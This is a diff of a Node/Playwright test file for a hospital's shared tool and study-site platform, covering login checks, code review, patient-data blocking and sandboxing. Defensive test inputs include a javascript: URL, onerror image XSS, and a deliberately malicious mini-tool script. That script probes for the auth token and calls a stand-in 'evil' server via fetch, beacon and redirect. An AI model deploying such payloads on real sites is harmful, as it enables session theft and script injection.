@@ -1,38 +1,50 @@
-// 醫院共用工具站（open.html、or-site.js、Open.gs、open-backend.gs）測試。只用假資料，不連網。
+// 醫院共用工具站（open.html、open-run.html、or-site.js、surg-site.js、Open.gs、open-backend.gs，讀書網站的 Surg.gs）測試。只用假資料，不連網。
 // 後端用真的 Open.gs 跑在假的資料表上；整頁部分要 Playwright（沒有就略過）。用法：node test/open-test.js
 const fs = require('fs'), vm = require('vm'), path = require('path'), http = require('http'), assert = require('assert');
 const ROOT = path.join(__dirname, '..'), rd = f => fs.readFileSync(path.join(ROOT, f), 'utf8'), plain = x => JSON.parse(JSON.stringify(x === undefined ? null : x));
 let n = 0; const ok = m => { n++; console.log('✓ ' + m); };
+const { fakeSheet } = require('./study-env.js');
 function env() {
-  const db = {}, cache = {}; let u = 0;
-  const ctx = { console, db,
+  const db = {}, cache = {}, props = { SURG_SHEET_ID: 'dept' }, books = {}; let u = 0;
+  const book = id => books[id] || (books[id] = { sheets: {}, getId: () => id, getSheetByName(x) { return this.sheets[x] || null; }, insertSheet(x) { return this.sheets[x] = fakeSheet(x); } });
+  const ctx = { console, db, props, books,
+    PropertiesService: { getScriptProperties: () => ({ getProperty: k => props[k] || null, setProperty: (k, v) => { props[k] = v; } }) },
+    SpreadsheetApp: { openById: id => book(id), create: () => book('ss' + (++u)) },
+    approved_: () => false, emails_: s => String(s || '').split(',').filter(Boolean),
     dataGet_: k => db[k] || null, dataSet_: (k, v) => { db[k] = v; },
     LockService: { getScriptLock: () => ({ waitLock() {}, releaseLock() {} }) },
     CacheService: { getScriptCache: () => ({ get: k => cache[k] || null, put: (k, v) => { cache[k] = v; } }) },
-    Utilities: { getUuid: () => require('crypto').createHash('md5').update('u' + (++u)).digest('hex') },
+    Utilities: { formatDate: (d, z, f) => f === 'yyyy-MM-dd' ? '2026-12-22' : '2026-12-22 08:00:00', getUuid: () => require('crypto').createHash('md5').update('u' + (++u)).digest('hex') },
     sessEmail_: s => ({ a: 'a@x.org', b: 'b@y.org', c: 'c@z.org', d: 'd@z.org', boss: 'boss@example.com' }[s] || ''), em_: e => String(e).trim().toLowerCase(), admin_: e => e === 'boss@example.com' };
-  vm.createContext(ctx); vm.runInContext(rd('Open.gs'), ctx);
+  vm.createContext(ctx); vm.runInContext(rd('Open.gs') + '\n' + rd('Surg.gs'), ctx);
   ctx.api = (sess, op, b) => plain(ctx.opApi_(Object.assign({ sess, action: 'op.' + op }, b || {})));
+  ctx.surg = (sess, op, b) => plain(ctx.surgApi_(Object.assign({ sess, action: 'surg.' + op }, b || {})));
   return ctx;
 }
 { // ---------- 後端 ----------
-  const E = env(), T = x => Object.assign({ t: '假工具', cat: '刀房', d: '說明', p: '整理：{{TEXT}}', vis: 'public' }, x);
+  const E = env(), T = x => Object.assign({ t: '假工具', cat: '刀房', d: '說明', html: '<h1>假</h1>', vis: 'public' }, x);
   assert.strictEqual(E.api('', 'list').me, false);
   assert.throws(() => E.api('', 'toolSave', { tool: T() }), /auth/);
-  const id = E.api('a', 'toolSave', { tool: T() }).id;
+  const sv = E.api('a', 'toolSave', { tool: T() }), id = sv.id; assert.strictEqual(sv.wait, true, '公開的程式要審核');
+  assert.strictEqual(E.api('b', 'list').tools.length, 0); assert.throws(() => E.api('b', 'app', { id }), /找不到/); assert.ok(E.api('a', 'app', { id }).wait);
+  E.api('boss', 'toolOk', { id }); assert.strictEqual(E.api('', 'app', { id }).html, '<h1>假</h1>', '公開後不用登入也能用');
+  const big = '=x'.repeat(50000), mine = E.api('a', 'toolSave', { tool: T({ vis: 'me', html: big }) }).id; assert.strictEqual(E.api('a', 'app', { id: mine }).html, big); assert.throws(() => E.api('boss', 'app', { id: mine }), /找不到/);
+  assert.ok(!JSON.stringify(E.db).includes('=x=x'), '程式碼不放 data 工作表'); assert.throws(() => E.api('a', 'toolSave', { tool: T({ html: 'x'.repeat(130000) }) }), /太大/);
+  assert.ok(!E.api('a', 'toolSave', { tool: T({ id, d: '只改說明' }) }).wait, '程式沒改不用重審');
+  assert.strictEqual(E.api('a', 'toolSave', { tool: T({ id, html: '<h1>改</h1>' }) }).wait, true, '程式改了要重審'); E.api('boss', 'toolOk', { id }); E.api('a', 'toolDel', { id: mine });
   let L = E.api('b', 'list');
   assert.strictEqual(L.tools.length, 1); assert.strictEqual(L.tools[0].can, false);
   assert.ok(!/a@x\.org/.test(JSON.stringify(L)), '不回傳別人的 email');
   assert.throws(() => E.api('b', 'toolSave', { tool: T({ id }) }), /改成我們的版本/);
   assert.throws(() => E.api('b', 'toolDel', { id }), /只有作者/);
-  assert.throws(() => E.api('a', 'toolSave', { tool: T({ p: '病歷號 12345678' }) }), /病歷號/);
+  assert.throws(() => E.api('a', 'toolSave', { tool: T({ d: '病歷號 12345678' }) }), /病歷號/); assert.throws(() => E.api('a', 'toolSave', { tool: T({ html: 'x A123456789' }) }), /身分證/);
   assert.throws(() => E.api('a', 'toolSave', { tool: T({ url: 'javascript:alert(1)' }) }), /https/);
-  ok('AI 工具：看不用登入、改要登入，只能改自己的，擋病人資料與怪網址，不外洩 email');
-  const lk = E.api('b', 'toolSave', { tool: T({ t: '連結', url: 'https://example.org/x' }) });
+  ok('小工具：公開的程式要審核、改了重審；看不用登入、改要登入，只能改自己的，擋病人資料與怪網址，不外洩 email');
+  const lk = E.api('b', 'toolSave', { tool: T({ t: '連結', html: '', url: 'https://example.org/x' }) });
   assert.strictEqual(lk.wait, true); assert.strictEqual(E.api('a', 'list').tools.length, 1);
   assert.throws(() => E.api('a', 'toolOk', { id: lk.id }), /管理員/);
   E.api('boss', 'toolOk', { id: lk.id }); assert.strictEqual(E.api('a', 'list').tools.length, 2);
-  assert.strictEqual(E.api('b', 'toolSave', { tool: T({ id: lk.id, url: 'https://evil.example/' }) }).wait, true, '換連結要重審');
+  assert.strictEqual(E.api('b', 'toolSave', { tool: T({ id: lk.id, html: '', url: 'https://evil.example/' }) }).wait, true, '換連結要重審');
   ['b', 'c', 'd'].forEach(s => E.api(s, 'toolFlag', { id })); assert.ok(!E.api('c', 'list').tools.some(t => t.id === id));
   assert.ok(E.api('boss', 'list').tools.some(t => t.id === id && t.flags === 3));
   ok('外部連結要管理員審核、換連結重審；3 人檢舉先下架');
@@ -53,9 +65,32 @@ function env() {
   assert.ok(/open\\\//.test(rd('Code.gs').match(/const PRIVATE_KEY=.*/)[0]) && /'Open\.gs'/.test(rd('Updater.gs')), 'open/ 不能公開讀寫；Updater 會安裝 Open.gs');
   ok('醫院：清掉網頁程式、不存請假值班、成員才能改、邀請碼、範本沒有人名');
 }
+{ // ---------- 讀書網站 ----------
+  const E = env(), Q = x => Object.assign({ name: '假內科讀書', by: '假醫院', vis: 'public', exams: [{ name: '筆試', cats: ['心臟', '胸腔'], mockN: 20, pass: 70 }, { name: '口試' }] }, x);
+  assert.throws(() => E.api('', 'quizNew', { quiz: Q() }), /auth/); assert.throws(() => E.api('a', 'quizNew', { quiz: Q({ exams: [] }) }), /至少/);
+  const code = E.api('a', 'quizNew', { quiz: Q({ name: '假<img>內科', color: 'red' }) }).code, v = E.api('', 'quiz', { code });
+  assert.ok(v.name === '假img內科' && v.color === '#17616e' && v.exams[0].pass === 0.7);
+  assert.ok(!/x\.org|"ss"|"inv"/.test(JSON.stringify(v) + JSON.stringify(E.api('b', 'list').quiz)), '不外洩 email、試算表、邀請碼');
+  const ex = 's:' + code + ':e1', q = i => ({ q: '假題目第' + i + '題', opts: ['甲', '乙', '丙'], ans: 'B', topic: '心臟' });
+  E.surg('a', 'upload', { exam: ex, kind: 'mcq', pub: true, rows: [q(1), q(2)] }); E.surg('b', 'upload', { exam: ex, kind: 'mcq', give: true, rows: [q(3)] });
+  assert.throws(() => E.surg('b', 'upload', { exam: ex, kind: 'mcq', pub: true, rows: [q(4)] }), /只有管理員/); assert.throws(() => E.surg('b', 'review', { exam: ex }), /只有管理員/);
+  const R = E.surg('a', 'review', { exam: ex }); assert.ok(R.n === 1 && R.list[0].who === '', '編輯看不到投稿者 email'); E.surg('a', 'reviewDo', { exam: ex, ids: [R.list[0].id], ok: true });
+  const I = E.surg('c', 'info', { exam: ex }); assert.deepStrictEqual([I.total, I.mockN, I.pass, I.inside, I.admin], [3, 20, 0.7, false, false]);
+  assert.strictEqual(E.surg('c', 'info', { exam: 's:' + code + ':e2' }).total, 0, '考試分開'); assert.strictEqual(E.surg('c', 'info', { exam: 'surg' }).total, 0, '不會混進外科讀書');
+  assert.throws(() => E.surg('c', 'info', { exam: 's:zzzzzzzz:e1' }), /找不到/); assert.throws(() => E.surg('a', 'review', { exam: 'surg' }), /只有管理員/, '網站編輯不是外科讀書的管理員');
+  ok('讀書網站：每站獨立題庫、編輯才能公開和審核、不外洩 email，不影響外科讀書');
+  assert.throws(() => E.api('b', 'quizNew', { from: code, quiz: { name: '複製' } }), /沒有開放/); assert.throws(() => E.api('b', 'quizSave', { code, quiz: { name: 'x' } }), /不是這個網站/);
+  E.surg('c', 'upload', { exam: ex, kind: 'mcq', rows: [q(9)] }); E.api('a', 'quizSave', { code, quiz: { copy: true } });
+  const c2 = E.api('b', 'quizNew', { from: code, quiz: { name: '複製' } }); assert.strictEqual(c2.n, 3, '個人題庫不會被複製'); assert.strictEqual(E.surg('d', 'info', { exam: 's:' + c2.code + ':e1' }).total, 3);
+  E.api('a', 'quizSave', { code, quiz: { exams: [{ k: 'e2', name: '口試' }, { name: '新的' }] } }); assert.deepStrictEqual(E.api('', 'quiz', { code }).exams.map(e => e.k), ['e2', 'e3'], '刪掉的考試代號不重複用');
+  const inv = E.api('a', 'list').quiz.find(x => x.code === code).inv; E.api('c', 'quizJoin', { inv }); assert.ok(E.surg('c', 'info', { exam: 's:' + code + ':e2' }).admin); assert.ok(E.api('c', 'quizDel', { code }).left);
+  ['b', 'c', 'd'].forEach(s => E.api(s, 'quizFlag', { code })); assert.ok(!E.api('d', 'list').quiz.some(x => x.code === code)); assert.throws(() => E.api('b', 'quizDel', { code }), /不是這個網站/); assert.ok(E.api('boss', 'quizDel', { code }).gone);
+  E.api('b', 'quizNew', { quiz: Q() }); E.api('b', 'quizNew', { quiz: Q() }); assert.throws(() => E.api('b', 'quizNew', { quiz: Q() }), /最多建立/);
+  ok('讀書網站：複製只帶公開題目、共同編輯、檢舉下架、數量上限');
+}
 // 各院自己的試算表後端
 function backend(tok) {
-  const { fakeSheet } = require('./study-env.js'); const rows = [];
+  const rows = [];
   const sh = { getLastRow: () => rows.length, getLastColumn: () => Math.max(1, ...rows.map(r => r.length)), getMaxColumns: () => 50, insertColumnsAfter() {},
     getRange: (r, c, nr, nc) => ({ getValues: () => Array.from({ length: nr }, (_, i) => Array.from({ length: nc }, (_, j) => (rows[r - 1 + i] || [])[c - 1 + j] ?? '')), setValues: v => { rows[r - 1] = v[0]; } }) };
   const ctx = { SpreadsheetApp: { getActiveSpreadsheet: () => ({ getSheetByName: () => sh }) }, LockService: { getScriptLock: () => ({ waitLock() {}, releaseLock() {} }) },
@@ -73,22 +108,32 @@ let chromium; try { ({ chromium } = require('playwright')); } catch (e) { consol
   const E = env(), B = backend('pw'), BE = 'https://script.google.com/macros/s/' + 'B'.repeat(30) + '/exec', bad = [];
   const srv = http.createServer((q, r) => { const f = path.join(ROOT, decodeURIComponent(q.url.split('?')[0])); if (!fs.existsSync(f)) { r.writeHead(404); return r.end(); } r.writeHead(200, { 'Content-Type': { '.html': 'text/html; charset=utf-8', '.js': 'text/javascript; charset=utf-8' }[path.extname(f)] || 'application/octet-stream' }); fs.createReadStream(f).pipe(r); });
   await new Promise(r => srv.listen(0, r)); const U = 'http://localhost:' + srv.address().port + '/';
+  const evil = [], es = http.createServer((q, r) => { evil.push(q.url); r.writeHead(200, { 'access-control-allow-origin': '*' }); r.end('x'); }); await new Promise(r => es.listen(0, r)); const EV = 'http://localhost:' + es.address().port;   // 真的伺服器：看小工具有沒有真的連出去
   const b = await chromium.launch(), ctx = await b.newContext({ viewport: { width: 1280, height: 900 }, serviceWorkers: 'block' });
-  await ctx.route(u => !u.href.startsWith(U), route => { const q = route.request(), u = new URL(q.url()), J = v => route.fulfill({ contentType: 'application/json', headers: { 'access-control-allow-origin': '*' }, body: typeof v === 'string' ? v : JSON.stringify(v) });
+  await ctx.route(u => !u.href.startsWith(U) && !u.href.startsWith(EV), route => { const q = route.request(), u = new URL(q.url()), J = v => route.fulfill({ contentType: 'application/json', headers: { 'access-control-allow-origin': '*' }, body: typeof v === 'string' ? v : JSON.stringify(v) });
     if (u.hostname !== 'script.google.com') return route.abort();
     if (u.href.startsWith(BE)) return J(q.method() === 'POST' ? B.doPost({ postData: { contents: q.postData() } }) : B.doGet({ parameter: Object.fromEntries(u.searchParams) }));
-    if (q.method() === 'POST') { const x = JSON.parse(q.postData()); if (/^op\./.test(x.action)) { try { return J({ ok: true, value: plain(E.opApi_(x)) }); } catch (e) { return J({ ok: false, err: e.message }); } } bad.push(q.postData().slice(0, 100)); return J({ ok: false }); }
+    if (q.method() === 'POST') { const x = JSON.parse(q.postData()); if (/^op\./.test(x.action) || /^surg\./.test(x.action) && /^s:/.test(x.exam)) { try { return J({ ok: true, value: plain(/^op/.test(x.action) ? E.opApi_(x) : E.surgApi_(x)) }); } catch (e) { return J({ ok: false, err: e.message }); } } bad.push(q.postData().slice(0, 100)); return J({ ok: false }); }
     if (u.searchParams.get('action') === 'authcfg') return J({ ok: true, value: { on: true, client: 'x' } });
     if (u.searchParams.get('action') === 'me') return J({ ok: true, value: { email: 'a@x.org', name: '測試' } });
     bad.push(u.search); return J({ ok: true, value: null }); });
   await ctx.addInitScript(() => { window.__x = 0; });
-  const p = await ctx.newPage(), errs = []; p.on('pageerror', e => errs.push(e.message)); let pw = ''; p.on('dialog', d => d.type() === 'prompt' ? d.accept(pw) : d.accept());
-  await p.goto(U + 'open.html'); await p.waitForSelector('text=刀表轉標準格式'); assert.ok(await p.isVisible('text=交班摘要'));
-  await p.click('[data-a=fork] >> nth=0'); await p.waitForSelector('text=登入後就能改成自己的版本'); ok('沒登入：內建工具能用，修改要登入');
+  const p = await ctx.newPage(), errs = []; p.on('pageerror', e => { if (!/'serviceWorker' property from 'Navigator'.*sandboxed/.test(e.message)) errs.push(e.message); });   // Playwright 的 serviceWorkers:block 在隔離框裡自己會報這個錯
+  let pw = ''; p.on('dialog', d => d.type() === 'prompt' ? d.accept(pw) : d.accept());
+  const shot = async f => { if (process.env.SHOT) await p.screenshot({ path: process.env.SHOT + '/' + f + '.png', fullPage: true }); };
+  await p.goto(U + 'open.html'); await p.waitForSelector('text=建你自己的讀書網站'); await shot('study0'); await p.click('[data-a=qnew]'); await p.waitForSelector('text=登入後就能建立讀書網站');
+  await p.goto(U + 'open.html#tools'); await p.waitForSelector('text=檢查清單'); assert.ok(!/提示詞/.test(await p.innerText('main')), '不是提示詞網站');
+  await p.click('[data-a=fork] >> nth=0'); await p.waitForSelector('text=登入後就能改成自己的版本'); ok('沒登入：看得到、能用，修改要登入');
+  // 內建小工具真的能用
+  const fr = async id => { await p.goto(U + 'open-run.html?t=' + id); await p.waitForSelector('iframe'); const f = await (await p.$('iframe')).contentFrame(); await f.waitForSelector('h1'); return f; };
+  let f = await fr('b-deid'); await f.fill('#i', '姓名：王小明 A123456789 0912-345-678 病歷號 1234567'); const o = await f.textContent('#o'); assert.ok(!/王小明|A1234|0912|1234567/.test(o) && /［姓名］/.test(o), o);
+  f = await fr('b-calc'); await f.fill('section:nth-of-type(1) input >> nth=0', '8'); await f.fill('section:nth-of-type(1) input >> nth=1', '40'); assert.ok(/0\.20/.test(await f.textContent('output')));
+  f = await fr('b-days'); await f.fill('#d', '2026-01-31'); assert.ok(/2026-02-07/.test(await f.textContent('#t')));
+  f = await fr('b-check'); await f.click('li input >> nth=0'); await p.waitForTimeout(200); f = await fr('b-check'); assert.ok(/^1 \//.test(await f.textContent('#n')), '勾選記得住'); await shot('run'); ok('內建小工具：去識別化、計算機、術後天數、檢查清單都能用，勾選會記住');
   await p.evaluate(() => { localStorage.setItem('or:auth', JSON.stringify({ token: 'a', me: { email: 'a@x.org', name: '測試' }, exp: Date.now() + 864e5 })); localStorage.setItem('or:days/2099-01-01', '{"real":1}'); });
   await p.goto(U + 'open.html#board'); await p.reload(); await p.waitForSelector('#hf');
   await p.fill('[name=name]', '測試醫院'); await p.fill('[name=dept]', '一般外科'); await p.fill('[name=rooms]', '1、2、5*'); await p.fill('[name=sur]', '假甲醫師、假乙醫師'); await p.fill('[name=res]', '假小明R3、假小華CR');
-  await p.click('#hf .btn'); await p.waitForSelector('text=打開刀房版'); if (process.env.SHOT) await p.screenshot({ path: process.env.SHOT + '/board-tab.png', fullPage: true });
+  await p.click('#hf .btn'); await p.waitForSelector('text=打開排班'); await shot('board-tab');
   await p.fill('#hf [name=name]', ''); await p.click('a:has-text("打開刀房版")'); await p.waitForSelector('#siteBar'); await p.waitForTimeout(1500);
   const board = U + 'index.html' + new URL(p.url()).search; const txt = () => p.evaluate(() => document.body.innerText + [...document.querySelectorAll('input,select')].map(e => e.value).join(' ') + [...document.querySelectorAll('[placeholder]')].map(e => e.placeholder).join(' '));
   assert.ok(/測試醫院 一般外科 刀房調度板/.test(await txt()));
@@ -111,6 +156,8 @@ let chromium; try { ({ chromium } = require('playwright')); } catch (e) { consol
   await p.click('[data-sput]'); await p.waitForSelector('text=✓ 已存回平台'); const code = new URL(board).searchParams.get('site');
   assert.strictEqual(E.api('', 'site', { code }).cfg.sur.length, 3); assert.ok(!JSON.stringify(E.db).includes('hernioplasty\\",\\"room') && !/Thyroidectomy/.test(JSON.stringify(E.db)), '刀表沒有上傳到平台');
   ok('設定存回平台，刀表沒有上傳，也沒有碰到我們科的資料');
+  await p.goto(board.replace('index', 'roster')); await p.waitForSelector('[data-act=edit]'); await p.waitForTimeout(500); await p.click('[data-act=edit]'); await p.click('[data-act=auto]'); await p.waitForTimeout(800); await p.click('[data-act=tab][data-v=out]'); await p.click('[data-act=board]'); await p.waitForTimeout(800);
+  const du = await p.evaluate(() => Object.keys(((JSON.parse(localStorage.getItem('or:config/main')) || {}).cfg || {}).duty || {}).length); assert.ok(du >= 28, '沒接試算表也能自動排班並套用到刀房版：' + du); assert.deepStrictEqual(bad, []); ok('排班：沒接試算表也能自動排班，套用到同一台裝置的刀房版'); await p.goto(board); await p.waitForSelector('#siteBar');
   // 接自己的試算表＋惡意內容
   pw = 'pw'; E.api('a', 'hospSave', { code, be: BE }); await p.goto(board); await p.waitForTimeout(3500); await p.waitForSelector('text=刀表同步到你們自己的試算表'); await p.waitForTimeout(1000);
   await imp(); await p.waitForTimeout(2500); assert.ok(B.rows.some(r => /^days\//.test(r[0]) && r.join('').includes('Thyroidectomy')), '刀表寫到自己的試算表');
@@ -121,11 +168,27 @@ let chromium; try { ({ chromium } = require('playwright')); } catch (e) { consol
   assert.strictEqual(await p.evaluate(() => window.__x), 0, '惡意內容沒有執行'); ok('接自己的試算表：輸入通行碼後同步；惡意設定、惡意刀表不會執行');
   // 原本的調度板不受影響
   await p.goto(U + 'open.html#tools'); assert.strictEqual(await p.evaluate(() => localStorage.getItem('or:days/2099-01-01')), '{"real":1}'); assert.strictEqual(await p.evaluate(() => localStorage.getItem('or:config/main')), null, '各院設定沒有混進原本的區');
-  await p.waitForSelector('text=刀表轉標準格式'); await p.click('[data-a=fork] >> nth=0'); await p.fill('#ef [name=t]', '我們的刀表格式'); await p.click('#ef .btn'); await p.waitForSelector('text=我們的刀表格式');
-  await p.click('article:has-text("我們的刀表格式") [data-a=use]'); await p.fill('#tx', '假刀表'); assert.ok(!/{{/.test(await p.textContent('pre')), '醫院、科別自動帶入');
-  if (process.env.SHOT) { await p.goto(U + 'open.html#tools'); await p.waitForTimeout(500); await p.screenshot({ path: process.env.SHOT + '/tools.png' }); await p.setViewportSize({ width: 390, height: 844 }); await p.screenshot({ path: process.env.SHOT + '/tools-m.png' }); await p.goto(U + 'open.html#others'); await p.waitForTimeout(400); await p.screenshot({ path: process.env.SHOT + '/others-m.png' }); await p.goto(board); await p.waitForTimeout(2000); await p.screenshot({ path: process.env.SHOT + '/site-m.png' }); }
+  // 排班各院版
+  await p.goto(board.replace('index', 'roster')); await p.waitForSelector('#siteBar'); await p.waitForTimeout(1500); assert.ok(/測試醫院 一般外科 住院醫師排班/.test(await txt())); assert.ok(/假小明/.test(await txt()), '人員帶進來');
+  await shot('roster'); for (const h of ['stats', 'set', 'out', 'grid']) { await p.click(`[data-act=tab][data-v=${h}]`); await p.waitForTimeout(200); await names('排班 ' + h); }
+  assert.strictEqual(await p.evaluate(() => navigator.sendBeacon('https://script.google.com/macros/s/x/exec', 'x')), false, '離開頁面的背景存檔也擋'); assert.deepStrictEqual(bad, [], '排班沒有碰我們科的資料'); ok('排班：用自己的人員、沒有我們科的名字、不碰我們科的資料');
+  // 小工具：改、試跑、隔離
+  await p.goto(U + 'open.html?edit=b-check#tools'); await p.waitForSelector('#ef [name=html]'); assert.ok(/檢查清單/.test(await p.inputValue('#ef [name=html]')), '帶入程式碼');
+  await p.fill('#ef [name=t]', '假惡意工具'); await p.fill('#ef [name=html]', `<h1 id=r>跑</h1><script>var R=[];try{parent.document.title;R.push('parent')}catch(e){}try{if(localStorage.getItem('or:auth'))R.push('auth')}catch(e){}localStorage.setItem('k','v');
+   fetch('${EV}/f').then(function(){R.push('fetch')},function(){}).then(function(){document.getElementById('r').textContent='結果:'+R.join();new Image().src='${EV}/i';location.href='${EV}/nav?x=1'})<\/script>`.replace('<\\/', '</'));
+  await p.click('#ef button.btn:not([type=button])'); await p.waitForSelector('article:has-text("假惡意工具")'); await shot('tools');
+   await p.click('article:has-text("假惡意工具") a:has-text("打開")'); await p.waitForSelector('iframe'); await p.waitForTimeout(1500); if (!evil.length) { await p.request.get(EV + '/check'); assert.deepStrictEqual(evil.splice(0), ['/check'], '伺服器有在數'); }
+  assert.deepStrictEqual(evil, [], '不能連網、不能轉到外部網站'); assert.strictEqual(await p.evaluate(() => Object.keys(localStorage).filter(k => /^openapp:t/.test(k)).map(k => localStorage.getItem(k)).join()), '{"k":"v"}', '只存進自己的區'); ok('小工具：改成自己的版本；隔離執行，讀不到登入資料、連不出去');
+  // 讀書網站：建立 → 貼考古題 → 練習
+  await p.goto(U + 'open.html#study'); await p.click('[data-a=qnew]'); await p.click('[data-p=md1]'); await p.fill('#qf [name=name]', '假國考讀書'); await p.check('#qf [name=pub]'); await shot('quiz-edit'); await p.click('#qf button.btn:not([type=button])'); await p.waitForSelector('text=建立好了');
+  await shot('study1'); await p.click('article:has-text("假國考讀書") a:has-text("上傳題目")'); await p.waitForSelector('text=直接貼上考古題文字'); assert.strictEqual(await p.textContent('h1'), '假國考讀書'); assert.ok(!/外專|ATLS|科務入口|外科讀書/.test(await p.innerText('body')), '沒有外科讀書的字');
+  await p.click('summary:has-text("貼上考題")'); await p.fill('[data-pt=q]', Array.from({ length: 6 }, (_, i) => `${i + 1}. 假題目${i + 1}？\n(A)甲 (B)乙 (C)<img src=x onerror=window.__x=9> (D)丁`).join('\n')); await p.fill('[data-pt=a]', '1-6 BBBBBB'); await p.click('[data-act=psplit]'); await p.waitForSelector('text=上傳這 6 題'); await shot('paste');
+  await p.check('#bpub'); await p.click('[data-act=pup]'); await p.waitForSelector('text=新增 6'); await p.click('nav >> text=刷題'); await p.waitForSelector('.qtext'); await p.click('[data-pick=B]'); await p.waitForSelector('text=✓ 答對'); await p.setViewportSize({ width: 390, height: 844 }); await shot('quiz-m'); await p.setViewportSize({ width: 1280, height: 900 });
+  await p.click('[data-exam$=e2]'); await p.waitForSelector('text=醫學（二）題庫還是空的'); assert.strictEqual(await p.evaluate(() => window.__x), 0); ok('讀書網站：選國考範本建立、貼考古題自動拆題、公開、刷題，考試分開');
+  if (process.env.SHOT) { await p.setViewportSize({ width: 390, height: 844 }); for (const h of ['study', 'tools', 'board']) { await p.goto(U + 'open.html#' + h); await p.waitForTimeout(400); await p.screenshot({ path: process.env.SHOT + '/' + h + '-m.png' }); } }
   // or-site.js 載入失敗：不能打開我們科的調度板
-  await ctx.route(/or-site\.js/, r => r.abort()); bad.length = 0; await p.goto(board).catch(() => {}); await p.waitForURL(/open\.html/); assert.ok(!bad.some(x => /key=days/.test(x)), '沒有讀我們科的刀表');
-  ok('改成自己的版本；or-site.js 沒載入就退回平台，不會打開我們科的刀表');
-  assert.deepStrictEqual(errs, [], '沒有 JS 錯誤'); await b.close(); srv.close(); console.log('共用工具站測試全部通過（' + n + ' 項）');
+  await ctx.route(/or-site\.js/, r => r.abort()); bad.length = 0; await p.goto(board).catch(() => {}); await p.waitForURL(/open\.html/); assert.ok(!bad.some(x => /key=days/.test(x)), '沒有讀我們科的刀表'); await p.goto(board.replace('index', 'roster')).catch(() => {}); await p.waitForURL(/open\.html/);
+  await ctx.route(/surg-site\.js/, r => r.abort()); await p.goto(U + 'surg.html?site=abc').catch(() => {}); await p.waitForURL(/open\.html#study/); assert.deepStrictEqual(bad, []);
+  ok('or-site.js、surg-site.js 沒載入就退回平台，不會打開我們科的資料');
+  assert.deepStrictEqual(errs, [], '沒有 JS 錯誤'); await b.close(); srv.close(); es.close(); console.log('共用工具站測試全部通過（' + n + ' 項）');
 })().catch(e => { console.error(e); process.exit(1); });
